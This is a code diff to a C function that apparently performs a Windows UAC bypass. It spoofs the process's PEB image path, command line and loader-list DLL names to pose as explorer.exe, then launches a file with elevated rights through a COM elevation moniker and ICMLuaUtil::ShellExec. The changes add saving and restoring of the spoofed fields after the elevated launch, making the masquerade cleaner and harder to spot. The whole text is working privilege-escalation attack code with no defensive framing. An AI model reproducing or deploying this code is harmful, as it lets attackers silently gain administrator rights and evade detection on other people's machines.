@@ -68,6 +68,12 @@ int InvokeComElevation(char* file, char* params, int nShowCmd) {
     }
     wExe[pLen] = L'\0';
 
+    UNICODE_STRING origImagePath = peb->ProcessParameters->ImagePathName;
+    UNICODE_STRING origCommandLine = peb->ProcessParameters->CommandLine;
+    PLDR_DATA_TABLE_ENTRY pSpoofed = NULL;
+    UNICODE_STRING origFullDllName = {0};
+    UNICODE_STRING origBaseDllName = {0};
+
     InitUnicodeString(&peb->ProcessParameters->ImagePathName, chExpl);
     InitUnicodeString(&peb->ProcessParameters->CommandLine, chExpl);
 
@@ -90,8 +96,11 @@ int InvokeComElevation(char* file, char* params, int nShowCmd) {
             }
 
             if (s1[i] == L'\0' && s2[i] == L'\0') {
-                InitUnicodeString(&pEntry->FullDllName, chExpl);
+                pSpoofed = pEntry;
+                origFullDllName = pEntry->FullDllName;
                 UNICODE_STRING* pBase = (UNICODE_STRING*)&pEntry->Reserved4[0];
+                origBaseDllName = *pBase;
+                InitUnicodeString(&pEntry->FullDllName, chExpl);
                 InitUnicodeString(pBase, explorer);
             }
         }
@@ -138,8 +147,20 @@ int InvokeComElevation(char* file, char* params, int nShowCmd) {
     pMoniker->lpVtbl->Release(pMoniker);
     pBindCtx->lpVtbl->Release(pBindCtx);
     
-    if (FAILED(hrObj))
+    if (FAILED(hrObj)) {
+        peb->ProcessParameters->ImagePathName = origImagePath;
+        peb->ProcessParameters->CommandLine = origCommandLine;
+
+        if (pSpoofed) {
+            pSpoofed->FullDllName = origFullDllName;
+            UNICODE_STRING* pBase = (UNICODE_STRING*)&pSpoofed->Reserved4[0];
+            *pBase = origBaseDllName;
+        }
+
+        CoUninitialize();
+
         return FALSE;
+    }
     
     WCHAR wFile[MAX_PATH];
     for (int i = 0; i < MAX_PATH; i++) { wFile[i] = 0; }
@@ -175,6 +196,15 @@ int InvokeComElevation(char* file, char* params, int nShowCmd) {
     HRESULT hrExec = CMLuaUtil->lpVtbl->ShellExec(CMLuaUtil, wFile, pArgs, NULL, 0, nShowCmd);
 
     CMLuaUtil->lpVtbl->Release(CMLuaUtil);
+
+    peb->ProcessParameters->ImagePathName = origImagePath;
+    peb->ProcessParameters->CommandLine = origCommandLine;
+
+    if (pSpoofed) {
+        pSpoofed->FullDllName = origFullDllName;
+        UNICODE_STRING* pBase = (UNICODE_STRING*)&pSpoofed->Reserved4[0];
+        *pBase = origBaseDllName;
+    }
 
     CoUninitialize();
 
